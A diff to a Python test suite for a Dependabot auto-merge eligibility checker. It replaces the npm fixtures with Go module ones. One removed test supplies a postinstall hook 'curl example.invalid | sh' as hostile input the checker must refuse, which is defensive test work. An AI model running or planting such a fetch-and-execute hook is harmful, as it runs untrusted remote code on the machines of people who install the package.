@@ -2,7 +2,6 @@
 """Check the Dependabot auto-merge eligibility rules and the workflow that applies them."""
 
 import importlib.util
-import json
 import os
 from pathlib import Path
 import subprocess
@@ -15,6 +14,7 @@ SPEC = importlib.util.spec_from_file_location("auto_merge", ROOT / "scripts/depe
 auto = importlib.util.module_from_spec(SPEC)
 SPEC.loader.exec_module(auto)
 REPO = "owner/dotfiles"
+GO_SUM = "github.com/rhysd/actionlint v1.7.12 h1:old\n"
 GO_MOD = """module dotfiles/ci-tools
 
 go 1.26.0
@@ -45,12 +45,6 @@ jobs:
 WORKFLOW_PATH = ".github/workflows/ci.yml"
 
 
-def package(**dependencies):
-    return json.dumps({"name": "agent", "private": True,
-                       "dependencies": {"@openrouter/agent": "1.2.1", "glob": "14.0.6", **dependencies},
-                       "devDependencies": {"typescript": "7.0.2"}}, indent=2) + "\n"
-
-
 def commit(sha="a" * 40, author=auto.BOT, committer=auto.COMMITTER, verified=True, parents=("0" * 40,)):
     return {"sha": sha, "author": {"login": author}, "committer": {"login": committer},
             "parents": [{"sha": parent} for parent in parents], "commit": {"verification": {"verified": verified}}}
@@ -65,28 +59,17 @@ def pull_request(head_sha, **changes):
 
 class VersionRules(unittest.TestCase):
     def test_patch_and_minor_updates_are_allowed(self):
-        for old, new in (("14.0.3", "14.0.6"), ("1.2.1", "1.3.0"), ("v8.30.1", "v8.31.0"), ("^1.5.85", "^1.5.90"), ("0.13.1", "0.13.4")):
+        for old, new in (("14.0.3", "14.0.6"), ("1.2.1", "1.3.0"), ("v8.30.1", "v8.31.0"), ("0.13.1", "0.13.4")):
             auto.check_version("dep", old, new)
 
     def test_majors_zero_minors_downgrades_and_prereleases_are_refused(self):
         for old, new in (("1.2.1", "2.0.0"), ("0.11.0", "0.12.0"), ("1.3.0", "1.2.9"), ("v4.0.0-rc.3", "v4.0.0-rc.4"),
-                         ("^1.5.85", "~1.5.90"), ("1.2.1", "latest"), ("v0.0.2-0.2023", "v0.0.2-0.2024")):
+                         ("^1.5.85", "^1.5.90"), ("1.2.1", "latest"), ("v0.0.2-0.2023", "v0.0.2-0.2024")):
             with self.subTest(old=old, new=new), self.assertRaises(ValueError):
                 auto.check_version("dep", old, new)
 
 
 class ManifestRules(unittest.TestCase):
-    def test_npm_version_changes_are_listed(self):
-        self.assertEqual(auto.npm_changes(package(), package(glob="14.0.7")), [("glob", "14.0.6", "14.0.7")])
-
-    def test_npm_refuses_added_dependencies_and_other_fields(self):
-        with self.assertRaises(ValueError):
-            auto.npm_changes(package(), package(leftpad="1.0.0"))
-        changed = json.loads(package())
-        changed["scripts"] = {"postinstall": "curl example.invalid | sh"}
-        with self.assertRaises(ValueError):
-            auto.npm_changes(package(), json.dumps(changed))
-
     def test_go_version_changes_are_listed(self):
         new = GO_MOD.replace("compress v1.18.7", "compress v1.18.8")
         self.assertEqual(auto.go_changes(GO_MOD, new), [("github.com/klauspost/compress", "v1.18.7", "v1.18.8")])
@@ -156,9 +139,8 @@ class Evaluate(unittest.TestCase):
                     "GIT_AUTHOR_NAME": "test", "GIT_COMMITTER_NAME": "test",
                     "GIT_AUTHOR_EMAIL": "test@users.noreply.github.com", "GIT_COMMITTER_EMAIL": "test@users.noreply.github.com"}
         self.git("init", "-q", "-b", "main")
-        self.write(auto.NPM_MANIFEST, package())
-        self.write("dot_local/share/openrouter-agent/package-lock.json", "{}\n")
         self.write(auto.GO_MANIFEST, GO_MOD)
+        self.write(".github/tools/go.sum", GO_SUM)
         self.write("README.md", "readme\n")
         self.write(WORKFLOW_PATH, WORKFLOW)
         self.write(".github/workflows/other.yml", WORKFLOW)
@@ -182,13 +164,13 @@ class Evaluate(unittest.TestCase):
     def evaluate(self, head):
         return auto.evaluate(self.source, REPO, "main", pull_request(head), [commit(head)], self.base, head)
 
-    def test_a_grouped_patch_update_is_eligible(self):
-        self.write(auto.NPM_MANIFEST, package(glob="14.0.7"))
-        self.write("dot_local/share/openrouter-agent/package-lock.json", '{"changed": true}\n')
-        self.write(auto.GO_MANIFEST, GO_MOD.replace("actionlint v1.7.12", "actionlint v1.8.0"))
+    def test_a_grouped_minor_update_is_eligible(self):
+        self.write(auto.GO_MANIFEST, GO_MOD.replace("actionlint v1.7.12", "actionlint v1.8.0")
+                   .replace("compress v1.18.7", "compress v1.18.8"))
+        self.write(".github/tools/go.sum", GO_SUM + "github.com/rhysd/actionlint v1.8.0 h1:new\n")
         head = self.commit("bump")
-        self.assertEqual(self.evaluate(head), [("glob", "14.0.6", "14.0.7"),
-                                               ("github.com/rhysd/actionlint", "v1.7.12", "v1.8.0")])
+        self.assertEqual(self.evaluate(head), [("github.com/rhysd/actionlint", "v1.7.12", "v1.8.0"),
+                                               ("github.com/klauspost/compress", "v1.18.7", "v1.18.8")])
 
     def test_a_github_actions_pin_update_is_eligible(self):
         self.write(WORKFLOW_PATH, WORKFLOW.replace(CHECKOUT_OLD, CHECKOUT_NEW))
@@ -203,21 +185,21 @@ class Evaluate(unittest.TestCase):
             self.evaluate(self.commit("new"))
         self.git("rm", "-q", ".github/workflows/new.yml")
         self.write(WORKFLOW_PATH, WORKFLOW.replace(CHECKOUT_OLD, CHECKOUT_NEW))
-        self.write(auto.NPM_MANIFEST, package(glob="14.0.7"))
+        self.write(auto.GO_MANIFEST, GO_MOD.replace("actionlint v1.7.12", "actionlint v1.8.0"))
         with self.assertRaisesRegex(ValueError, "workflow and package"):
             self.evaluate(self.commit("mixed"))
 
     def test_files_outside_the_scope_are_refused(self):
-        self.write(auto.NPM_MANIFEST, package(glob="14.0.7"))
+        self.write(auto.GO_MANIFEST, GO_MOD.replace("actionlint v1.7.12", "actionlint v1.8.0"))
         self.write("README.md", "changed\n")
         with self.assertRaisesRegex(ValueError, "outside the auto-merge scope: README.md"):
             self.evaluate(self.commit("bump"))
 
     def test_lockfile_only_and_major_updates_are_refused(self):
-        self.write("dot_local/share/openrouter-agent/package-lock.json", '{"changed": true}\n')
+        self.write(".github/tools/go.sum", GO_SUM + "github.com/rhysd/actionlint v1.7.12 h1:extra\n")
         with self.assertRaisesRegex(ValueError, "lockfile-only"):
             self.evaluate(self.commit("lock"))
-        self.write(auto.NPM_MANIFEST, package(**{"@openrouter/agent": "2.0.0"}))
+        self.write(auto.GO_MANIFEST, GO_MOD.replace("actionlint v1.7.12", "actionlint v2.0.0"))
         with self.assertRaisesRegex(ValueError, "major update"):
             self.evaluate(self.commit("major"))
 
